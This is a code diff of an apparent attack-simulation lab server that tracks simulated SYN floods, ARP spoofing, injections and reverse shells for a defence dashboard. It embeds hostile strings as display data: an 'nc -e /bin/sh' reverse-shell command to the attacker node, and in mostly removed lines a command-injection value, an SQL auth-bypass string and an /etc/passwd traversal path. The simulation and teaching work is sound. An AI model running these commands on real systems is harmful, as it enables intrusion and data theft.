@@ -63,36 +63,67 @@ function broadcastAutoMitigation() {
   });
 }
 
-async function processRuleHitsWithAutoMitigation(hits: DetectionRuleHitEvent[]) {
-  if (!hits.length || isResettingLab) return;
-  let anyTriggered = false;
-  let shieldChanged = false;
+interface ProcessRuleHitsResult {
+  anyTriggered: boolean;
+  shieldChanged: boolean;
+  enabledShields: Set<'l1' | 'l2' | 'l3'>;
+}
+
+async function processRuleHitsWithAutoMitigation(
+  hits: DetectionRuleHitEvent[],
+): Promise<ProcessRuleHitsResult> {
+  const result: ProcessRuleHitsResult = {
+    anyTriggered: false,
+    shieldChanged: false,
+    enabledShields: new Set(),
+  };
+  if (!hits.length || isResettingLab) return result;
   for (const hit of hits) {
     const prevMitigation = hit.mitigation_applied;
     const rule = detectionEngine.getRule(hit.rule_id);
     const outcome = await defense.handleRuleHitAutoMitigation(hit, rule);
     if (outcome.triggered) {
-      anyTriggered = true;
+      result.anyTriggered = true;
       detectionEngine.markHitMitigated(hit, prevMitigation);
       if (outcome.shield_enabled === 'l1' || outcome.shield_enabled === 'l2') {
         applyLayerSideEffects(outcome.shield_enabled, true);
-        shieldChanged = true;
+        result.shieldChanged = true;
+        result.enabledShields.add(outcome.shield_enabled);
       } else if (outcome.shield_enabled === 'l3') {
-        shieldChanged = true;
+        if (osL7State.reverse_shell.active && osL7State.reverse_shell.kind !== 'ssh_chain') {
+          osL7State.pstree = createCleanProcessTree();
+          osL7State.suspicious_processes = [];
+          osL7State.reverse_shell = {
+            ...osL7State.reverse_shell,
+            active: false,
+            spawned_at: null,
+            shell_cmd: null,
+            pid: null,
+          };
+          osL7State.fd_metrics.process_count = countTreeProcesses(osL7State.pstree);
+          osL7State.last_updated = new Date().toISOString();
+          io.emit('OS_L7_STATE_UPDATE', {
+            os_l7_state: osL7State,
+            metrics: socketMetrics,
+          });
+        }
+        result.shieldChanged = true;
+        result.enabledShields.add('l3');
       }
     }
   }
-  if (isResettingLab) return;
+  if (isResettingLab) return result;
   io.emit('RULE_HIT_UPDATE', {
     hits,
     rule_stats: detectionEngine.getRuleStats(),
   });
-  if (shieldChanged) {
+  if (result.shieldChanged) {
     broadcastDefense();
   }
-  if (anyTriggered) {
+  if (result.anyTriggered) {
     broadcastAutoMitigation();
   }
+  return result;
 }
 const lanHeartbeat = new LanHeartbeatService(
   lanConfigManager,
@@ -102,6 +133,35 @@ const lanHeartbeat = new LanHeartbeatService(
   },
 );
 const attackEvents = new Map<string, AttackEvent>();
+
+// Theo dõi phiên S3 (FD Exhaustion) đang chạy để tránh packet sniffer cổng 22 kích hoạt nhầm L1-SSH-001
+const activeS3Runs = new Map<string, number>();
+const activeS1Runs = new Map<string, number>();
+let lastS3EndedAtMs = 0;
+const S3_RUN_TTL_MS = 60_000;
+const S3_SSH_SUPPRESS_GRACE_MS = 5_000;
+
+function pruneActiveRuns(runs: Map<string, number>, nowMs: number) {
+  for (const [runId, ts] of runs.entries()) {
+    if (nowMs - ts > S3_RUN_TTL_MS) {
+      runs.delete(runId);
+    }
+  }
+}
+
+function isS3SuppressingSshPackets(nowMs: number = Date.now()): boolean {
+  pruneActiveRuns(activeS1Runs, nowMs);
+  if (activeS1Runs.size > 0) return false;
+  pruneActiveRuns(activeS3Runs, nowMs);
+  if (activeS3Runs.size > 0) return true;
+  return lastS3EndedAtMs > 0 && nowMs - lastS3EndedAtMs <= S3_SSH_SUPPRESS_GRACE_MS;
+}
+
+function resetScenarioRunTrackers() {
+  activeS3Runs.clear();
+  activeS1Runs.clear();
+  lastS3EndedAtMs = 0;
+}
 const validateAttack = new Ajv({ strict: false }).compile<AttackEvent>(JSON.parse(readFileSync(config.attackSchema, 'utf8')));
 const socketMetrics = {
   source: 'simulated' as 'simulated' | 'host_agent',
@@ -159,23 +219,66 @@ const networkState: NetworkAttackState = {
   mitm_active: false,
   arp_table: createCleanArpTable(),
   sniffed_packets: [],
-  rst_injection: {
-    active: false,
-    disrupted_sessions: 0,
-    last_rst_at: null,
-    last_seq_num: null,
-    victim_ip: config.nodes.client,
-    target_ip: config.nodes.target,
-  },
   syn_history: Array(SYN_HISTORY_LENGTH).fill(0),
+  syn_pps: 0,
+  syn_pps_history: Array(SYN_HISTORY_LENGTH).fill(0),
+  syn_dropped_pps: 0,
+  syn_dropped_total: 0,
   last_updated: new Date().toISOString(),
 };
+
+let synPpsBucketSec: number | null = null;
+let synPpsBucketCount = 0;
+let synDroppedBucketCount = 0;
+let lastSynPacketAtMs = 0;
 
 function recordSynHistory(value: number) {
   networkState.syn_history.push(value);
   if (networkState.syn_history.length > SYN_HISTORY_LENGTH) {
     networkState.syn_history.shift();
   }
+  networkState.last_updated = new Date().toISOString();
+}
+
+function advanceSynPpsBucketsTo(targetSec: number): boolean {
+  if (synPpsBucketSec === null) {
+    synPpsBucketSec = targetSec;
+    synPpsBucketCount = 0;
+    synDroppedBucketCount = 0;
+    return false;
+  }
+  const delta = targetSec - synPpsBucketSec;
+  if (delta <= 0) return false;
+
+  const history = networkState.syn_pps_history!;
+  const steps = Math.min(delta, SYN_HISTORY_LENGTH);
+  for (let i = 0; i < steps; i++) {
+    history.push(0);
+    if (history.length > SYN_HISTORY_LENGTH) {
+      history.shift();
+    }
+  }
+  synPpsBucketSec = targetSec;
+  synPpsBucketCount = 0;
+  synDroppedBucketCount = 0;
+  networkState.syn_pps = 0;
+  networkState.syn_dropped_pps = 0;
+  networkState.last_updated = new Date().toISOString();
+  return true;
+}
+
+function recordCapturedSynPackets(totalSyn: number, droppedSyn: number, nowMs: number = Date.now()) {
+  if (totalSyn <= 0) return;
+  const sec = Math.floor(nowMs / 1000);
+  advanceSynPpsBucketsTo(sec);
+  synPpsBucketCount += totalSyn;
+  synDroppedBucketCount += droppedSyn;
+  lastSynPacketAtMs = nowMs;
+  const history = networkState.syn_pps_history!;
+  history[history.length - 1] = synPpsBucketCount;
+  networkState.syn_pps = synPpsBucketCount;
+  networkState.syn_dropped_pps = synDroppedBucketCount;
+  networkState.syn_dropped_total = (networkState.syn_dropped_total || 0) + droppedSyn;
   networkState.last_updated = new Date().toISOString();
 }
 
@@ -200,15 +303,15 @@ function resetNetworkState() {
   networkState.mitm_active = false;
   networkState.arp_table = createCleanArpTable();
   networkState.sniffed_packets = [];
-  networkState.rst_injection = {
-    active: false,
-    disrupted_sessions: 0,
-    last_rst_at: null,
-    last_seq_num: null,
-    victim_ip: config.nodes.client,
-    target_ip: config.nodes.target,
-  };
   networkState.syn_history = Array(SYN_HISTORY_LENGTH).fill(0);
+  networkState.syn_pps = 0;
+  networkState.syn_pps_history = Array(SYN_HISTORY_LENGTH).fill(0);
+  networkState.syn_dropped_pps = 0;
+  networkState.syn_dropped_total = 0;
+  synPpsBucketSec = null;
+  synPpsBucketCount = 0;
+  synDroppedBucketCount = 0;
+  lastSynPacketAtMs = 0;
   networkState.last_updated = new Date().toISOString();
 }
 
@@ -370,7 +473,7 @@ function updateKillChainStageFromTag(tag: string, blocked: boolean, blockedByLab
   else if (tag === 'SQL_INJECTION' || tag === 'BRUTE_FORCE') stageNum = 2;
   else if (tag === 'COMMAND_INJECTION' || tag === 'REVERSE_SHELL') stageNum = 3;
   else if (tag === 'PATH_TRAVERSAL') stageNum = 4;
-  else if (tag === 'SYN_FLOOD' || tag === 'FD_EXHAUSTION' || tag === 'RST_INJECTION') stageNum = 5;
+  else if (tag === 'SYN_FLOOD' || tag === 'FD_EXHAUSTION') stageNum = 5;
 
   if (!stageNum) return;
 
@@ -382,6 +485,7 @@ function updateKillChainStageFromTag(tag: string, blocked: boolean, blockedByLab
   if (item) {
     item.state = blocked ? 'BLOCKED' : 'COMPROMISED';
     item.blocked_by = blocked ? blockedByLabel : null;
+    item.last_tag = tag;
     if (customSummary) item.summary = customSummary;
     item.executed_at = now;
   }
@@ -424,62 +528,115 @@ function countTreeProcesses(nodes: ProcessTreeNode[]): number {
   return count;
 }
 
-function spawnReverseShellInTree(shellCmd?: string, hackerPort = 4444) {
+function mergeArpTable(existing: ArpCacheEntry[], incoming: ArpCacheEntry[]): ArpCacheEntry[] {
+  const byIp = new Map<string, ArpCacheEntry>();
+  for (const entry of existing) {
+    if (entry && entry.ip) byIp.set(entry.ip, entry);
+  }
+  for (const entry of incoming) {
+    if (entry && entry.ip) byIp.set(entry.ip, entry);
+  }
+  return Array.from(byIp.values());
+}
+
+function spawnReverseShellInTree(
+  shellCmd?: string,
+  hackerPort = 4444,
+  kind: 'reverse_shell' | 'ssh_chain' = 'reverse_shell',
+) {
   const now = new Date().toISOString();
-  const cmdStr = shellCmd || `nc -e /bin/sh ${config.nodes.attacker} ${hackerPort}`;
+  const isSshChain = kind === 'ssh_chain';
+  const effectivePort = isSshChain ? (hackerPort === 4444 ? 22 : hackerPort) : hackerPort;
+  const cmdStr =
+    shellCmd ||
+    (isSshChain
+      ? 'ssh_chain -> remote command execution'
+      : `nc -e /bin/sh ${config.nodes.attacker} ${effectivePort}`);
   const shPid = 412;
   const ncPid = 413;
 
   const cleanTree = createCleanProcessTree();
   const rootNode = cleanTree[0];
-  const nodeServerProc = rootNode?.children?.find((c) => c.name === 'node');
-  if (nodeServerProc) {
-    nodeServerProc.children = [
-      ...(nodeServerProc.children || []),
-      {
-        pid: shPid,
-        name: '/bin/sh',
-        cmd: `/bin/sh -c "ping -c 1 127.0.0.1; ${cmdStr}"`,
-        user: 'node',
-        suspicious: true,
-        children: [
-          {
-            pid: ncPid,
-            name: 'nc',
-            cmd: cmdStr,
-            user: 'node',
-            suspicious: true,
-            children: [
-              {
-                pid: 414,
-                name: '/bin/sh',
-                cmd: '/bin/sh -i (interactive reverse shell)',
-                user: 'node',
-                suspicious: true,
-              },
-            ],
-          },
-        ],
-      },
-    ];
+
+  if (isSshChain) {
+    const sshdProc = rootNode?.children?.find((c) => c.name === 'sshd');
+    const targetParent = sshdProc || rootNode;
+    if (targetParent) {
+      targetParent.children = [
+        ...(targetParent.children || []),
+        {
+          pid: shPid,
+          name: 'sshd',
+          cmd: `sshd: lab-user@${config.nodes.attacker}`,
+          user: '1001',
+          suspicious: true,
+          children: [
+            {
+              pid: ncPid,
+              name: 'python3',
+              cmd: cmdStr,
+              user: '1001',
+              suspicious: true,
+            },
+          ],
+        },
+      ];
+    }
+    osL7State.pstree = cleanTree;
+    osL7State.suspicious_processes = [`sshd: lab-user@${config.nodes.attacker}`, cmdStr];
+  } else {
+    const nodeServerProc = rootNode?.children?.find((c) => c.name === 'node');
+    if (nodeServerProc) {
+      nodeServerProc.children = [
+        ...(nodeServerProc.children || []),
+        {
+          pid: shPid,
+          name: '/bin/sh',
+          cmd: `/bin/sh -c "ping -c 1 127.0.0.1; ${cmdStr}"`,
+          user: 'node',
+          suspicious: true,
+          children: [
+            {
+              pid: ncPid,
+              name: 'nc',
+              cmd: cmdStr,
+              user: 'node',
+              suspicious: true,
+              children: [
+                {
+                  pid: 414,
+                  name: '/bin/sh',
+                  cmd: '/bin/sh -i (interactive reverse shell)',
+                  user: 'node',
+                  suspicious: true,
+                },
+              ],
+            },
+          ],
+        },
+      ];
+    }
+    osL7State.pstree = cleanTree;
+    osL7State.suspicious_processes = ['/bin/sh -c', cmdStr, '/bin/sh -i'];
   }
 
-  osL7State.pstree = cleanTree;
-  osL7State.suspicious_processes = ['/bin/sh -c', cmdStr, '/bin/sh -i'];
   osL7State.reverse_shell = {
     active: true,
+    kind,
     spawned_at: now,
     shell_cmd: cmdStr,
     server_ip: config.nodes.target,
     hacker_ip: config.nodes.attacker,
-    hacker_port: hackerPort,
+    hacker_port: effectivePort,
     pid: ncPid,
   };
   osL7State.fd_metrics.process_count = countTreeProcesses(osL7State.pstree);
   updateFdMetrics(
     Math.max(osL7State.fd_metrics.open_fds + 18, 76),
     undefined,
-    `socket:[reverse-shell -> ${config.nodes.attacker}:${hackerPort}]`,
+    isSshChain
+      ? `socket:[ssh-chain -> ${config.nodes.attacker}:${effectivePort}]`
+      : `socket:[reverse-shell -> ${config.nodes.attacker}:${effectivePort}]`,
   );
   osL7State.last_updated = now;
 }
@@ -506,7 +663,7 @@ function appendL7Alert(alert: Omit<L7SecurityAlert, 'id' | 'timestamp'> & { id?:
   return entry;
 }
 
-function updateOsAndL7FromLog(log: TelemetryLog) {
+function updateOsAndL7FromLog(log: TelemetryLog, options?: { autoMitigatedL3?: boolean }) {
   const tag = log.attack_tag || 'NORMAL';
   const summary = typeof log.payload_summary === 'object' && log.payload_summary !== null
     ? (log.payload_summary as Record<string, unknown>)
@@ -527,16 +684,26 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
     log.status_code === 429;
   const ts = typeof log.timestamp === 'string' ? log.timestamp : new Date().toISOString();
 
+  const offendingPayload =
+    typeof log.rule_match?.offending_payload === 'string' && log.rule_match.offending_payload.trim()
+      ? log.rule_match.offending_payload.trim()
+      : null;
+
   if (tag === 'SQL_INJECTION') {
     osL7State.l7_counters.sqli_count += 1;
-    const rawUser = typeof body.username === 'string' ? body.username : "admin' OR '1'='1' --";
+    const rawUser =
+      typeof body.username === 'string'
+        ? body.username
+        : typeof query.q === 'string'
+          ? query.q
+          : offendingPayload;
     appendL7Alert({
       timestamp: ts,
       category: 'SQL_INJECTION',
       severity: 'CRITICAL',
       client_ip: log.client_ip,
       endpoint: log.endpoint,
-      payload_preview: `username="${rawUser}" (SQL Auth Bypass)`,
+      payload_preview: rawUser ? `payload="${rawUser}" (SQL Injection)` : `endpoint="${log.endpoint}" (SQL Injection)`,
       status_code: log.status_code,
       blocked: isBlocked && log.status_code !== 200,
     });
@@ -544,33 +711,45 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
     tag === 'BRUTE_FORCE' ||
     (log.endpoint.includes('login') && (log.status_code === 401 || log.status_code === 429) && tag !== 'SQL_INJECTION')
   ) {
-    osL7State.l7_counters.brute_force_count += 1;
-    const attempts = typeof summary.attempts_count === 'number'
+    const isExplicitBrute =
+      tag === 'BRUTE_FORCE' ||
+      log.status_code === 429 ||
+      log.defense_action === 'rate_limited';
+    const trackedAttempts = typeof summary.attempts_count === 'number'
       ? summary.attempts_count
       : (bruteForceAttemptsTracker += 1);
-    const rateRps = typeof summary.rate_rps === 'number' ? summary.rate_rps : 1;
-    const userTarget = typeof body.username === 'string' ? body.username : 'admin';
-    const passGuess = typeof body.password === 'string' ? body.password : ` wordlist#${attempts}`;
-    appendL7Alert({
-      timestamp: ts,
-      category: 'BRUTE_FORCE',
-      severity: attempts >= 5 ? 'CRITICAL' : 'HIGH',
-      client_ip: log.client_ip,
-      endpoint: log.endpoint,
-      payload_preview: `user="${userTarget}" pass="${passGuess}" (${attempts} attempts @ ${rateRps} req/s)`,
-      status_code: log.status_code,
-      blocked: log.status_code === 429 || log.defense_action === 'rate_limited',
-      attempts_count: attempts,
-      rate_rps: rateRps,
-    });
+    if (isExplicitBrute || trackedAttempts >= 3) {
+      osL7State.l7_counters.brute_force_count += 1;
+      const rateRps = typeof summary.rate_rps === 'number' ? summary.rate_rps : undefined;
+      const userTarget = typeof body.username === 'string' ? body.username : '(unknown)';
+      const passInfo = typeof body.password === 'string' ? ` pass="${body.password}"` : '';
+      const rateInfo = rateRps !== undefined ? ` @ ${rateRps} req/s` : '';
+      appendL7Alert({
+        timestamp: ts,
+        category: 'BRUTE_FORCE',
+        severity: trackedAttempts >= 5 ? 'CRITICAL' : 'HIGH',
+        client_ip: log.client_ip,
+        endpoint: log.endpoint,
+        payload_preview: `user="${userTarget}"${passInfo} (${trackedAttempts} attempts${rateInfo})`,
+        status_code: log.status_code,
+        blocked: log.status_code === 429 || log.defense_action === 'rate_limited',
+        attempts_count: trackedAttempts,
+        rate_rps: rateRps,
+      });
+    }
   } else if (tag === 'COMMAND_INJECTION' || tag === 'REVERSE_SHELL') {
     osL7State.l7_counters.cmd_injection_count += 1;
     const hostParam = typeof query.host === 'string'
       ? query.host
       : typeof summary.shell_cmd === 'string'
         ? summary.shell_cmd
-        : `127.0.0.1; nc -e /bin/sh ${config.nodes.attacker} 4444`;
-    const blockedByL3 = (log.status_code >= 400 || log.defense_action === 'blocked' || log.defense_action === 'sanitized') && tag !== 'REVERSE_SHELL';
+        : offendingPayload || log.endpoint;
+    const blockedByL3 =
+      (Boolean(options?.autoMitigatedL3) ||
+        log.status_code >= 400 ||
+        log.defense_action === 'blocked' ||
+        log.defense_action === 'sanitized') &&
+      tag !== 'REVERSE_SHELL';
     const blockedByL2 = defense.l2Os;
     const blocked = blockedByL3 || blockedByL2;
     appendL7Alert({
@@ -588,8 +767,8 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
     if (!blocked) {
       const shellCmd = typeof summary.shell_cmd === 'string'
         ? summary.shell_cmd
-        : `nc -e /bin/sh ${config.nodes.attacker} 4444`;
-      spawnReverseShellInTree(shellCmd);
+        : hostParam;
+      spawnReverseShellInTree(shellCmd, 4444, 'reverse_shell');
     }
   } else if (tag === 'PATH_TRAVERSAL') {
     osL7State.l7_counters.path_traversal_count += 1;
@@ -599,7 +778,7 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
         ? query.file
         : typeof summary.target_file === 'string'
           ? summary.target_file
-          : '../../../../etc/passwd';
+          : offendingPayload || log.endpoint;
     const blocked = log.status_code >= 400 || log.defense_action === 'blocked' || log.defense_action === 'sanitized';
     appendL7Alert({
       timestamp: ts,
@@ -611,8 +790,13 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
       status_code: log.status_code,
       blocked,
     });
-    if (!blocked) {
-      updateFdMetrics(osL7State.fd_metrics.open_fds + 6, undefined, targetFile.includes('environ') ? '/proc/self/environ' : '/etc/passwd');
+    if (!blocked && targetFile) {
+      const detectedSensitiveFile = targetFile.includes('environ')
+        ? '/proc/self/environ'
+        : targetFile.includes('passwd')
+          ? '/etc/passwd'
+          : targetFile;
+      updateFdMetrics(osL7State.fd_metrics.open_fds + 6, undefined, detectedSensitiveFile);
     }
   } else if (tag === 'FD_EXHAUSTION' || tag === 'FORK_BOMB') {
     if (defense.l2Os) {
@@ -620,14 +804,23 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
       updateFdMetrics(Math.min(180, osL7State.fd_metrics.open_fds + 24), 512);
       osL7State.fd_metrics.process_count = Math.min(12, osL7State.fd_metrics.process_count);
     } else {
-      const requestedFds = typeof summary.open_fds === 'number' ? summary.open_fds : 960;
+      const requestedFds = typeof summary.open_fds === 'number' ? summary.open_fds : osL7State.fd_metrics.open_fds;
       const maxFds = typeof summary.max_fds === 'number' ? summary.max_fds : osL7State.fd_metrics.max_fds;
-      updateFdMetrics(requestedFds, maxFds, '/tmp/fd_exhaust_hold_* (x900)');
-      osL7State.fd_metrics.process_count = tag === 'FORK_BOMB' ? 128 : Math.max(8, osL7State.fd_metrics.process_count);
+      updateFdMetrics(requestedFds, maxFds);
+      if (tag === 'FORK_BOMB') {
+        osL7State.fd_metrics.process_count = Math.max(osL7State.fd_metrics.process_count, 64);
+      }
     }
   } else if (tag === 'HEAVY_DOS') {
     osL7State.l7_counters.heavy_dos_count += 1;
-    const iter = typeof query.iterations === 'number' ? query.iterations : 500000;
+    const iter =
+      typeof query.iterations === 'number'
+        ? query.iterations
+        : typeof query.iterations === 'string' && /^\d+$/.test(query.iterations)
+          ? Number(query.iterations)
+          : typeof log.rule_match?.observed_value === 'number'
+            ? log.rule_match.observed_value
+            : null;
     const blocked = log.status_code === 429 || log.defense_action === 'rate_limited';
     appendL7Alert({
       timestamp: ts,
@@ -635,7 +828,9 @@ function updateOsAndL7FromLog(log: TelemetryLog) {
       severity: 'HIGH',
       client_ip: log.client_ip,
       endpoint: log.endpoint,
-      payload_preview: `Heavy Report CPU Exhaustion (iterations=${iter})`,
+      payload_preview: iter !== null
+        ? `Heavy Report CPU Exhaustion (iterations=${iter})`
+        : `Heavy Report CPU Exhaustion (${log.endpoint})`,
       status_code: log.status_code,
       blocked,
     });
@@ -720,57 +915,50 @@ function extractSniffedInfoFromLog(log: TelemetryLog) {
 function updateTcpMetrics(log: TelemetryLog) {
   const isAttack = Boolean(log.is_suspicious || (log.attack_tag && log.attack_tag !== 'NORMAL'));
 
+  const isSimulatedHost = socketMetrics.source !== 'host_agent';
+
   if (log.attack_tag === 'SYN_FLOOD') {
-    if (defense.l1Network) {
-      // L1 Network Shield (iptables SYN_FLOOD_LIMIT) drops SYN flood packets at L4 perimeter
-      socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 2, 18);
-    } else if (defense.l2Os) {
-      // L2 OS Shield (net.ipv4.tcp_syncookies=1) prevents half-open backlog saturation
-      socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 6, 32);
-    } else {
-      socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 25, 250);
+    if (isSimulatedHost) {
+      if (defense.l1Network) {
+        // L1 Network Shield (iptables SYN_FLOOD_LIMIT) drops SYN flood packets at L4 perimeter
+        socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 2, 18);
+      } else if (defense.l2Os) {
+        // L2 OS Shield (net.ipv4.tcp_syncookies=1) prevents half-open backlog saturation
+        socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 6, 32);
+      } else {
+        socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 25, 250);
+      }
     }
   } else if (log.attack_tag === 'ARP_SPOOF') {
     if (!defense.l1Network) {
       poisonArpCache();
       extractSniffedInfoFromLog(log);
     }
-  } else if (log.attack_tag === 'RST_INJECTION') {
-    if (!defense.l1Network) {
-      const summary = typeof log.payload_summary === 'object' && log.payload_summary !== null
-        ? (log.payload_summary as Record<string, unknown>)
-        : {};
-      const seqNum = typeof summary.seq_num === 'number'
-        ? summary.seq_num
-        : Math.floor(100000000 + Math.random() * 900000000);
-      networkState.rst_injection = {
-        active: true,
-        disrupted_sessions: networkState.rst_injection.disrupted_sessions + 1,
-        last_rst_at: new Date().toISOString(),
-        last_seq_num: seqNum,
-        victim_ip: config.nodes.client,
-        target_ip: config.nodes.target,
-      };
-      socketMetrics.established = Math.max(1, socketMetrics.established - 4);
-      socketMetrics.time_wait = Math.min(socketMetrics.time_wait + 3, 40);
-    }
   } else if (log.attack_tag === 'HEAVY_DOS') {
-    socketMetrics.established = Math.min(socketMetrics.established + 8, 120);
-    socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 5, 80);
+    if (isSimulatedHost) {
+      socketMetrics.established = Math.min(socketMetrics.established + 8, 120);
+      socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 5, 80);
+    }
   } else if (isAttack) {
-    socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 2, 40);
+    if (isSimulatedHost) {
+      socketMetrics.syn_recv = Math.min(socketMetrics.syn_recv + 2, 40);
+    }
   } else {
     // Lưu lượng bình thường
-    socketMetrics.established = Math.max(8, Math.min(socketMetrics.established + 1, 60));
-    socketMetrics.time_wait = Math.min(socketMetrics.time_wait + 1, 30);
+    if (isSimulatedHost) {
+      socketMetrics.established = Math.max(8, Math.min(socketMetrics.established + 1, 60));
+      socketMetrics.time_wait = Math.min(socketMetrics.time_wait + 1, 30);
+    }
     // Nếu đang bị MitM ARP Spoofing (và Khiên L1 tắt), mọi request từ Client đều đi qua Hacker và bị Sniff!
     if (networkState.mitm_active && !defense.l1Network) {
       extractSniffedInfoFromLog(log);
     }
   }
 
-  recordSynHistory(socketMetrics.syn_recv);
-  socketMetrics.last_updated = new Date().toISOString();
+  if (isSimulatedHost) {
+    recordSynHistory(socketMetrics.syn_recv);
+    socketMetrics.last_updated = new Date().toISOString();
+  }
 }
 
 let isResettingLab = false;
@@ -803,6 +991,25 @@ const synDecayInterval = setInterval(() => {
 synDecayInterval.unref();
 server.on('close', () => clearInterval(synDecayInterval));
 
+// Dịch cửa sổ 1 giây của tốc độ gói TCP SYN thật (PCAP SYN/s) về 0 khi hết luồng gói tin
+const synPpsTickInterval = setInterval(() => {
+  if (isResettingLab || synPpsBucketSec === null) return;
+  const history = networkState.syn_pps_history!;
+  const hasActiveValues = (networkState.syn_pps || 0) > 0 || history.some((v) => v > 0);
+  if (!hasActiveValues) return;
+  const nowMs = Date.now();
+  if (nowMs - lastSynPacketAtMs < 1100) return;
+  const nowSec = Math.floor(nowMs / 1000);
+  if (advanceSynPpsBucketsTo(nowSec)) {
+    io.emit('NETWORK_STATE_UPDATE', {
+      network_state: networkState,
+      metrics: socketMetrics,
+    });
+  }
+}, 1000);
+synPpsTickInterval.unref();
+server.on('close', () => clearInterval(synPpsTickInterval));
+
 // ==========================================
 // REST API ENDPOINTS
 // ==========================================
@@ -811,7 +1018,7 @@ server.on('close', () => clearInterval(synDecayInterval));
  * POST /api/telemetry
  * Điểm tiếp nhận bản tin TelemetryLog từ Target App, Client hoặc Attacker
  */
-app.post('/api/telemetry', (req: Request, res: Response) => {
+app.post('/api/telemetry', async (req: Request, res: Response) => {
   const log: TelemetryLog = req.body;
 
   if (!log || !log.endpoint || typeof log.status_code !== 'number') {
@@ -833,14 +1040,34 @@ app.post('/api/telemetry', (req: Request, res: Response) => {
   // 1. Lưu vào Ring Buffer (FIFO, max 300)
   telemetryBuffer.push(log);
 
-  // 2. Cập nhật chỉ số socket & trạng thái OS/L7 (W4-T1)
-  updateTcpMetrics(log);
-  updateOsAndL7FromLog(log);
+  // 2a. F2-T1: Đánh giá Detection Rules Engine (L7) & chạy Auto-Mitigation TRƯỚC khi cập nhật trạng thái UI
+  const l7Detection = detectionEngine.evaluateL7Telemetry(log, defense.getLayersState(), {
+    target: config.nodes.target,
+    attacker: config.nodes.attacker,
+  });
+  let autoMitigationResult: ProcessRuleHitsResult = {
+    anyTriggered: false,
+    shieldChanged: false,
+    enabledShields: new Set(),
+  };
+  if (l7Detection.rule_hit) {
+    autoMitigationResult = await processRuleHitsWithAutoMitigation([l7Detection.rule_hit]);
+  }
 
-  // 2b. W6-ALL: Tự động cập nhật thanh tiến trình Kill Chain dựa trên bản tin Telemetry
+  const autoMitState = defense.getAutoMitigationState();
+  const autoMitigatedL3 =
+    autoMitigationResult.enabledShields.has('l3') ||
+    (autoMitigationResult.anyTriggered && l7Detection.rule_hit?.defense_layer === 'L3_APP') ||
+    (autoMitState.enabled && autoMitState.auto_enable_shield && defense.state === true);
+
+  // 2b. Cập nhật chỉ số socket & trạng thái OS/L7 (W4-T1)
+  updateTcpMetrics(log);
+  updateOsAndL7FromLog(log, { autoMitigatedL3 });
+
+  // 2c. W6-ALL: Tự động cập nhật thanh tiến trình Kill Chain dựa trên bản tin Telemetry
   const tag = log.attack_tag || 'NORMAL';
   if (tag !== 'NORMAL') {
-    const blockedByL1 = defense.l1Network && (tag === 'ARP_SPOOF' || tag === 'RST_INJECTION' || tag === 'SYN_FLOOD');
+    const blockedByL1 = defense.l1Network && (tag === 'ARP_SPOOF' || tag === 'SYN_FLOOD');
     const blockedByL2 =
       defense.l2Os &&
       ((tag === 'SYN_FLOOD' && !defense.l1Network) ||
@@ -848,10 +1075,11 @@ app.post('/api/telemetry', (req: Request, res: Response) => {
         tag === 'FORK_BOMB' ||
         ((tag === 'COMMAND_INJECTION' || tag === 'REVERSE_SHELL') && log.status_code < 400));
     const blockedByL3 =
+      autoMitigatedL3 ||
       log.defense_action === 'blocked' ||
       log.defense_action === 'sanitized' ||
       log.defense_action === 'rate_limited' ||
-      (log.status_code >= 400 && log.status_code < 500 && tag !== 'RST_INJECTION');
+      (log.status_code >= 400 && log.status_code < 500);
     const isBlocked = Boolean(blockedByL1 || blockedByL2 || blockedByL3);
     const shieldLabel = blockedByL1
       ? 'L1_NETWORK_SHIELD'
@@ -862,12 +1090,6 @@ app.post('/api/telemetry', (req: Request, res: Response) => {
           : null;
     updateKillChainStageFromTag(tag, isBlocked, shieldLabel);
   }
-
-  // 2c. F2-T1: Đánh giá Detection Rules Engine (L7) & đẩy vào Live Packet Inspector
-  const l7Detection = detectionEngine.evaluateL7Telemetry(log, defense.getLayersState(), {
-    target: config.nodes.target,
-    attacker: config.nodes.attacker,
-  });
 
   // 2d. Đồng bộ ngược nếu Target App tự động chặn IP (L7 Auto-Block / L7 IP Ban)
   const logMeta =
@@ -923,9 +1145,6 @@ app.post('/api/telemetry', (req: Request, res: Response) => {
     packets: [l7Detection.packet],
     packet_stats: detectionEngine.getPacketStats(),
   });
-  if (l7Detection.rule_hit) {
-    void processRuleHitsWithAutoMitigation([l7Detection.rule_hit]);
-  }
 
   res.status(200).json({
     success: true,
@@ -961,6 +1180,7 @@ app.get('/api/telemetry/history', (req: Request, res: Response) => {
 app.delete('/api/telemetry/clear', (req: Request, res: Response) => {
   telemetryBuffer.clear();
   attackEvents.clear();
+  resetScenarioRunTrackers();
   socketMetrics.syn_recv = 0;
   socketMetrics.established = 12;
   socketMetrics.time_wait = 4;
@@ -995,6 +1215,7 @@ app.delete('/api/telemetry/clear', (req: Request, res: Response) => {
 function clearLocalTelemetryState() {
   telemetryBuffer.clear();
   attackEvents.clear();
+  resetScenarioRunTrackers();
   socketMetrics.syn_recv = 0;
   socketMetrics.established = 12;
   socketMetrics.time_wait = 4;
@@ -1146,17 +1367,6 @@ app.post('/api/telemetry/network', (req: Request, res: Response) => {
     appendSniffedPacket(body.sniffed_packet);
   }
 
-  if (body.rst_event && typeof body.rst_event === 'object') {
-    networkState.rst_injection = {
-      active: true,
-      disrupted_sessions: networkState.rst_injection.disrupted_sessions + 1,
-      last_rst_at: new Date().toISOString(),
-      last_seq_num: typeof body.rst_event.seq_num === 'number' ? body.rst_event.seq_num : 402918231,
-      victim_ip: body.rst_event.victim_ip || config.nodes.client,
-      target_ip: body.rst_event.target_ip || config.nodes.target,
-    };
-  }
-
   if (typeof body.syn_recv === 'number') {
     socketMetrics.syn_recv = Math.max(0, Math.min(250, body.syn_recv));
